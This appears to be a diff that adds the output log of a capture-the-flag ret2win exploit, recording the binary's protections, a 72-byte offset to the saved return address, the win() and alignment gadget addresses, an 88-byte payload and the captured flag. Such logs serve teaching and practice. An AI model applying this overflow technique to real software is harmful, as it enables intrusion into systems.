@@ -1,0 +1,11 @@
+    protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
+[*] Offset from the buffer to the saved return address (from the disassembly of vuln)
+    disassembly: 4013ae:	lea    rax,[rbp-0x40]  ->  buffer at rbp-0x40
+    offset: 72
+    win(): 0x401368
+    ret gadget (alignment): 0x40101a
+[*] Send 88 bytes: padding + ret + win
+    program output: lo, AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA@
+You reached win()!
+FLAG{return_to_win}
+[+] FLAG: FLAG{return_to_win}
